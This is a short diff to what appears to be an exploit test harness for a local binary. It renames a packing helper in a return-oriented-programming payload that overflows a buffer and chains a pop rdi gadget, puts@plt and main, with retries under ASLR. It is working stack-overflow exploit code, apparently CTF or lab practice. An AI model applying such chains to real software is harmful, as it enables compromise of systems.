@@ -26,7 +26,7 @@ def run() -> bool:
     main = elf.symbols["main"]
     log.info(f"pop rdi={pop_rdi:#x} msg={msg:#x} puts@plt={puts_plt:#x} main={main:#x}")
 
-    payload = flat(b"A" * OFFSET, p64(pop_rdi), p64(msg), p64(puts_plt), p64(main))
+    payload = flat_arch(b"A" * OFFSET, p64(pop_rdi), p64(msg), p64(puts_plt), p64(main))
     for attempt in range(1, 4):
         io = spawn(BIN, no_aslr=False)
         io.sendline(payload)
